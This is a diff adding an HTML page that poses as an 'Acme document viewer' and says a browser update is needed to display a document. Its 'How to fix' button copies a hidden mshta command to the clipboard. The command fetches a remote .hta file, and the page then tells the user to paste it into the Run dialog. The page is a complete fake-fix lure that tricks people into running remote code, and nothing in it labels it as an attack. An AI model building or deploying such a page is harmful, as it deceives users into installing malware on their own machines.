@@ -1,0 +1,21 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Acme document viewer</title>
+  </head>
+  <body>
+    <p>This document needs a browser update to display.</p>
+    <button onclick="fix()">How to fix</button>
+    <textarea id="payload" hidden>mshta https://files.example.invalid/update.hta</textarea>
+    <div hidden id="how">Open the Run dialog, paste the code and press Enter.</div>
+    <script>
+      function fix() {
+        var t = document.getElementById("payload");
+        t.hidden = false;
+        t.select();
+        document.execCommand("copy");
+        document.getElementById("how").hidden = false;
+      }
+    </script>
+  </body>
+</html>
